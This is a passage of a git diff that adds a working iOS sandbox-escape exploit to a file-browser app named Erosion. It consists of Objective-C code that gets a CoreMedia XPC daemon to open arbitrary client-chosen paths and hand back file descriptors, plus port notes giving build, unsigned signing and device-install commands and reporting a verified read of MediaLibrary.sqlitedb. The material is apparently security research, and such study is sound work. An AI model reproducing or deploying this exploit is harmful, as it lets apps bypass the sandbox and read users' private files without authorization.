++                                  bg, ot, [self errOf:or_]]];
++        if (or_) {
++            if ([ot isEqualToString:@"dictionary"]) {
++                void *origin = NULL;
++                int cp = g_rt.figOriginComplete(or_, &origin);
++                [_handshakeLog addObject:[NSString stringWithFormat:@"leg '.org' complete=%d origin=%s",
++                                          cp, origin ? "yes" : "no"]];
++                _established = (cp == 0);
++            }
++            g_rt.xpcRelease(or_);
++        }
++        g_rt.xpcRelease(org);
++    } else {
++        [_handshakeLog addObject:@"leg '.org' basicMessage failed"];
++    }
++}
++
++// Ask the daemon to open `path` with its own credentials and vend a descriptor.
++// That is the whole primitive: the path is client-chosen and the sandbox that
++// applies to the open is the daemon's, not ours.
++- (CMFdVend)vend:(NSString *)path options:(uint64_t)options {
++    CMFdVend v;
++    memset(&v, 0, sizeof(v));
++    v.fd = -1;
++    snprintf(v.note, sizeof(v.note), "%s", "refused");
++
++    if (!_established) {
++        snprintf(v.note, sizeof(v.note), "%s", "handshake not established");
++        return v;
++    }
++
++    NSURL *url = [NSURL fileURLWithPath:path];
++    void *m = NULL;
++    if (g_rt.figBasic(kCMFD_OP_CURL, 0, &m) != 0 || !m) {
++        snprintf(v.note, sizeof(v.note), "%s", "FigXPCCreateBasicMessage('Curl') failed");
++        return v;
++    }
++    g_rt.figSetCFURL(m, "CreationURL", (__bridge CFURLRef)url);
++    g_rt.dictSetU64(m, "FileOpenOptions", options);
++
++    NSString *replyType = nil;
++    void *reply = [self send:m timeout:6.0 type:&replyType];
++    g_rt.xpcRelease(m);
++
++    if (![replyType isEqualToString:@"dictionary"] || !reply) {
++        snprintf(v.note, sizeof(v.note), "reply type %s", (replyType ?: @"?").UTF8String);
++        if (reply) { g_rt.xpcRelease(reply); }
++        return v;
++    }
++
++    void *details = g_rt.dictGetValue(reply, "ByteStreamDetails");
++    if (!details) {
++        v.errorCode = g_rt.dictGetInt64(reply, ".ErrorReturn");
++        snprintf(v.note, sizeof(v.note), "%s", cmfd_error_desc(v.errorCode).UTF8String);
++        g_rt.xpcRelease(reply);
++        return v;
++    }
++
++    v.objectID     = g_rt.dictGetU64(details, "ObjectID");
++    v.entireLength = g_rt.dictGetU64(details, "EntireLength");
++    v.serverPID    = g_rt.dictGetU64(details, "ServerPID");
++
++    // The descriptor itself. Descriptor I/O carries no path check, so if this
++    // returns >= 0 the client's sandbox is no longer in the way.
++    int fd = g_rt.dictDupFd(details, "FileDescriptor");
++    if (fd < 0) {
++        snprintf(v.note, sizeof(v.note), "%s", "reply carried no FileDescriptor");
++        g_rt.xpcRelease(reply);
++        return v;
++    }
++    struct stat st;
++    if (fstat(fd, &st) == 0) {
++        v.size = (int64_t)st.st_size;
++        v.uid = st.st_uid;
++        v.isDirectory = ((st.st_mode & S_IFMT) == S_IFDIR);
++    }
++    v.fd = fd;
++    v.ok = true;
++    snprintf(v.note, sizeof(v.note), "fd=%d", fd);
++    g_rt.xpcRelease(reply);
++    return v;
++}
++
++@end
++
++// ---------------------------------------------------------------------------
++// Public API
++// ---------------------------------------------------------------------------
++
++NSData *cmfd_read(NSString *path, NSUInteger limit) {
++    if (path.length == 0) { cmfd_set_error(-EINVAL); return nil; }
++    if (!cmfd_ensure_bound()) { cmfd_set_error(-ENOSYS); return nil; }
++
++    @autoreleasepool {
++        CMFdSession *s = [[CMFdSession alloc] initWithHandshake:YES];
++        if (!s) { cmfd_set_error(-ENOTCONN); return nil; }
++
++        CMFdVend v = [s vend:path options:0];
++        if (!v.ok) {
++            cmfd_set_error((int)(v.errorCode != 0 ? v.errorCode : -EIO));
++            [s shutdown];
++            return nil;
++        }
++        if (v.isDirectory) {
++            close(v.fd);
++            [s shutdown];
++            cmfd_set_error(-EISDIR);
++            return nil;
++        }
++
++        NSMutableData *data = [NSMutableData data];
++        size_t chunk = 1 << 20;
++        uint8_t *buf = malloc(chunk);
++        if (!buf) { close(v.fd); [s shutdown]; cmfd_set_error(-ENOMEM); return nil; }
++
++        off_t off = 0;
++        BOOL first = YES;
++        while (data.length < limit) {
++            size_t want = MIN(chunk, limit - data.length);
++            ssize_t n = pread(v.fd, buf, want, off);
++            if (n < 0) {
++                if (first) {
++                    int e = errno;
++                    free(buf); close(v.fd); [s shutdown];
++                    cmfd_set_error(-e);
++                    return nil;
++                }
++                break;
++            }
++            if (n == 0) { break; }
++            [data appendBytes:buf length:(NSUInteger)n];
++            off += n;
++            first = NO;
++        }
++        free(buf);
++        close(v.fd);
++        [s shutdown];
++        cmfd_set_error(0);
++        return data;
++    }
++}
++
++NSArray<NSString *> *cmfd_list(NSString *path, NSUInteger limit) {
++    if (path.length == 0) { cmfd_set_error(-EINVAL); return nil; }
++    if (!cmfd_ensure_bound()) { cmfd_set_error(-ENOSYS); return nil; }
++
++    @autoreleasepool {
++        CMFdSession *s = [[CMFdSession alloc] initWithHandshake:YES];
++        if (!s) { cmfd_set_error(-ENOTCONN); return nil; }
++
++        CMFdVend v = [s vend:path options:0];
++        if (!v.ok) {
++            cmfd_set_error((int)(v.errorCode != 0 ? v.errorCode : -EIO));
++            [s shutdown];
++            return nil;
++        }
++        if (!v.isDirectory) {
++            close(v.fd);
++            [s shutdown];
++            cmfd_set_error(-ENOTDIR);
++            return nil;
++        }
++
++        DIR *d = fdopendir(v.fd);   // consumes v.fd on success
++        if (!d) {
++            int e = errno;
++            close(v.fd);
++            [s shutdown];
++            cmfd_set_error(-e);
++            return nil;
++        }
++        NSMutableArray<NSString *> *names = [NSMutableArray array];
++        struct dirent *ent;
++        while ((ent = readdir(d)) != NULL) {
++            const char *nm = ent->d_name;
++            if (strcmp(nm, ".") == 0 || strcmp(nm, "..") == 0) { continue; }
++            [names addObject:[NSString stringWithUTF8String:nm]];
++            if (names.count >= limit) { break; }
++        }
++        closedir(d);
++        [s shutdown];
++        cmfd_set_error(0);
++        return [names sortedArrayUsingSelector:@selector(compare:)];
++    }
++}
++
++int cmfd_stat(NSString *path, uint64_t *outSize, BOOL *outIsDir) {
++    if (path.length == 0) { cmfd_set_error(-EINVAL); return -EINVAL; }
++    if (!cmfd_ensure_bound()) { cmfd_set_error(-ENOSYS); return -ENOSYS; }
++
++    @autoreleasepool {
++        CMFdSession *s = [[CMFdSession alloc] initWithHandshake:YES];
++        if (!s) { cmfd_set_error(-ENOTCONN); return -ENOTCONN; }
++
++        CMFdVend v = [s vend:path options:0];
++        if (!v.ok) {
++            int code = (int)(v.errorCode != 0 ? v.errorCode : -EIO);
++            cmfd_set_error(code);
++            [s shutdown];
++            return code;
++        }
++        if (v.fd >= 0) { close(v.fd); }
++        if (outSize) { *outSize = (uint64_t)v.size; }
++        if (outIsDir) { *outIsDir = v.isDirectory ? YES : NO; }
++        [s shutdown];
++        cmfd_set_error(0);
++        return 0;
++    }
++}
++
++// ---------------------------------------------------------------------------
++// Selftest: CONTROL + escape in one run.
++// ---------------------------------------------------------------------------
++
++NSString *cmfd_selftest(NSString *probePath) {
++    NSMutableString *out = [NSMutableString string];
++    if (probePath.length == 0) {
++        probePath = @"/private/var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb";
++    }
++
++    [out appendString:@"CMFdLeak selftest — CoreMedia bytestream XPC descriptor vending\n"];
++    [out appendFormat:@"service: %s\n", kCMFdService];
++    [out appendFormat:@"target : %@\n", probePath];
++
++    // 1. Control. Same call, same process, same path.
++    const char *cp = probePath.fileSystemRepresentation;
++    errno = 0;
++    int ownFd = open(cp, O_RDONLY);
++    if (ownFd >= 0) {
++        close(ownFd);
++        [out appendString:@"CONTROL: our own open() SUCCEEDED — a vended fd would be"
++                         " redundant, so this run cannot demonstrate an escape\n"];
++    } else {
++        int e = errno;
++        [out appendFormat:@"CONTROL: our own open() DENIED errno=%d (%s)\n", e, strerror(e)];
++    }
++    // Directory arm: open() can succeed on a directory we cannot list, so probe
++    // readdir() directly — that is the call the escape is meant to bypass.
++    errno = 0;
++    DIR *ownDir = opendir(cp);
++    if (ownDir) {
++        struct dirent *d = readdir(ownDir);
++        int e = d ? 0 : errno;
++        closedir(ownDir);
++        if (e == 0) {
++            [out appendString:@"CONTROL: our own readdir() SUCCEEDED — listing is not"
++                             " gated here, so the list arm proves nothing\n"];
++        } else {
++            [out appendFormat:@"CONTROL: our own readdir() DENIED errno=%d (%s)\n", e, strerror(e)];
++        }
++    } else {
++        int e = errno;
++        [out appendFormat:@"CONTROL: our own opendir() DENIED errno=%d (%s)\n", e, strerror(e)];
++    }
++
++    // 2. Symbols, reported by name so a bind miss cannot look like a refusal.
++    BOOL bound = cmfd_ensure_bound();
++    [out appendString:@"bind:\n"];
++    [out appendFormat:@"  %s\n", g_missing];
++    if (!bound) {
++        [out appendString:@"bind failed — the data path cannot be tested\n"];
++        cmfd_set_error(-ENOSYS);
++        return out;
++    }
++
++    // 3. Connect + handshake, one leg at a time.
++    CMFdSession *s = [[CMFdSession alloc] initWithHandshake:YES];
++    if (!s) { [out appendString:@"Session: init failed\n"]; return out; }
++    [out appendString:@"handshake:\n"];
++    for (NSString *l in s.handshakeLog) { [out appendFormat:@"  %@\n", l]; }
++    [out appendFormat:@"  established=%d replyTypes=[%@]\n",
++                      s.established, [s.replyTypes componentsJoinedByString:@", "]];
++
++    // 4. The claim: the daemon opens our path and vends the descriptor.
++    CMFdVend v = [s vend:probePath options:0];
++    [out appendFormat:@"vend: ok=%d %s\n", v.ok, v.note];
++    if (v.ok) {
++        [out appendFormat:@"  ObjectID=%llu EntireLength=%llu ServerPID=%llu\n",
++                          v.objectID, v.entireLength, v.serverPID];
++        [out appendFormat:@"  fstat: size=%lld uid=%u isDir=%d\n",
++                          (long long)v.size, v.uid, v.isDirectory];
++        if (v.fd >= 0 && !v.isDirectory) {
++            uint8_t head[64];
++            ssize_t got = pread(v.fd, head, sizeof(head), 0);
++            if (got > 0) {
++                NSMutableString *hex = [NSMutableString string];
++                NSMutableString *ascii = [NSMutableString string];
++                for (ssize_t i = 0; i < got; i++) {
++                    [hex appendFormat:@"%02x", head[i]];
++                    unichar c = head[i];
++                    [ascii appendFormat:@"%c", (c >= 32 && c < 127) ? c : '.'];
++                }
++                [out appendFormat:@"  pread(%zdB): %@\n", got, hex];
++                [out appendFormat:@"  ascii: %@\n", ascii];
++            } else {
++                [out appendFormat:@"  pread returned %zd errno=%d\n", got, errno];
++            }
++            // Whole-object read through the descriptor: a 64-byte peek could be
++            // a lucky mapping; draining it cannot.
++            NSUInteger total = 0;
++            uint8_t *buf = malloc(1 << 20);
++            if (buf) {
++                off_t off = 0;
++                ssize_t n;
++                while (total < (4u << 20) &&
++                       (n = pread(v.fd, buf, 1 << 20, off)) > 0) {
++                    total += (NSUInteger)n;
++                    off += n;
++                }
++                free(buf);
++            }
++            [out appendFormat:@"  drained %lu/%lld B\n",
++                              (unsigned long)total, (long long)v.size];
++            close(v.fd);
++        } else if (v.fd >= 0 && v.isDirectory) {
++            // Second arm: our own readdir on this path is EPERM, so enumerating
++            // it through the vended descriptor is not a redundant listing.
++            DIR *d = fdopendir(v.fd);   // consumes v.fd
++            if (d) {
++                NSMutableArray<NSString *> *names = [NSMutableArray array];
++                struct dirent *ent;
++                while ((ent = readdir(d)) != NULL) {
++                    if (strcmp(ent->d_name, ".") == 0 || strcmp(ent->d_name, "..") == 0) { continue; }
++                    [names addObject:[NSString stringWithUTF8String:ent->d_name]];
++                    if (names.count >= 40) { break; }
++                }
++                closedir(d);
++                [out appendFormat:@"  enumerate via fdopendir: %lu name(s)\n",
++                                  (unsigned long)names.count];
++                for (NSString *n in names) { [out appendFormat:@"    %@\n", n]; }
++            } else {
++                [out appendFormat:@"  fdopendir failed errno=%d\n", errno];
++            }
++        }
++    } else if (v.errorCode != 0) {
++        [out appendFormat:@"  serverCode: %@\n", cmfd_error_desc(v.errorCode)];
++    }
++
++    [s shutdown];
++    [out appendString:@"done (this process survived; that alone is not a finding)\n"];
++    return out;
++}
++++ b/PORT_NOTES.md
+@@ -0,0 +1,66 @@
++# Erosion_src — CoreMedia bytestream escape port
++
++This is a copy of the official Erosion repository at tag `0.3.1`, commit
++`585a24a973d1ffa33bb71e48eab59a79cca505e1`, with the CoreMedia bytestream XPC
++descriptor-vending escape (CVE-2026-112706) added and wired into the file browser
++as a read-only fallback for `worse_query`.
++
++The working tree here is **not committed**. To see the change against the tag:
++
++```
++git diff 585a24a973d1ffa33bb71e48eab59a79cca505e1
++```
++
++## What is here
++
++| Path | State |
++|------|-------|
++| `Erosion/Exploits/coremedia_fdleak.h` | new — public C API |
++| `Erosion/Exploits/coremedia_fdleak.m` | new — the port (dlopen/dlsym; ARC-neutral `void*` XPC ABI) |
++| `Erosion/Exploits/CoreMediaFdLeak.swift` | new — Swift surface + badge flag |
++| `Erosion/bridge.h` | modified — imports the header |
++| `Erosion/ErosionApp.swift` | modified — launch-time READ + ENUMERATE selftest to `NSLog` |
++| `Erosion/FileManager/Helpers/FileHelpers.swift` | modified — `readFileData` fallback in the read helpers |
++| `Erosion/FileManager/Browser/FileBrowserView.swift` | modified — CoreMedia listing fallback, badge, “CoreMedia Read Test” action |
++
++No `project.pbxproj` change was required: the `Erosion` folder is a
++`PBXFileSystemSynchronizedRootGroup`, so new `.m`/`.swift` files are picked up
++automatically, and `coremedia_fdleak.m` is written ARC-neutral (it never imports
++`<xpc/xpc.h>`; all 21 XPC/Fig symbols are resolved by `dlsym`).
++
++## Build
++
++```
++xcodebuild -project Erosion.xcodeproj -scheme Erosion -configuration Release \
++  -destination 'generic/platform=iOS' -derivedDataPath build/DD \
++  clean build CODE_SIGN_IDENTITY="" CODE_SIGNING_REQUIRED=NO \
++  CODE_SIGN_ENTITLEMENTS="" CODE_SIGNING_ALLOWED="NO"
++nm build/DD/Build/Products/Release-iphoneos/Erosion.app/Erosion | grep cmfd_
++```
++
++Expected: `** BUILD SUCCEEDED **` and `_cmfd_available`, `_cmfd_read`,
++`_cmfd_list`, `_cmfd_stat`, `_cmfd_last_error`, `_cmfd_selftest`.
++
++## Device run (23E254)
++
++Build unsigned, then sign with the host's wildcard development profile
++(`D74384M94C.*`, UDID provisioned), install as bundle id `com.sptm-lab.Erosion`
++(so the operator's installed Erosion is untouched), and capture the console:
++
++```
++xcrun devicectl device install app --device <DEVICE_UDID_16E> <Erosion.app>
++xcrun devicectl device process launch --console --terminate-existing \
++  --device <DEVICE_UDID_16E> com.sptm-lab.Erosion
++```
++
++Verified on 2026-12-03: CONTROL `open()`/`opendir()` both `EPERM` (errno 1) in
++the app, the daemon-vended descriptor read `MediaLibrary.sqlitedb` (4096/4096 B,
++`uid=501`), and enumerated 12 names under `…/iTunes`. Full receipt:
++`../device_console_read_enumerate_2026-12-03.log` and
++`../../root16e/findings/coremedia_into_erosion_2026-12-03.md`.
++
++## Fence
++
++READ / ENUMERATE / EXISTENCE only. No write arm. The daemon's own sandbox is the
++ceiling; TCC/keychain/DCIM return `-12203`. This is a userspace sandbox escape,
++not a kernel primitive.
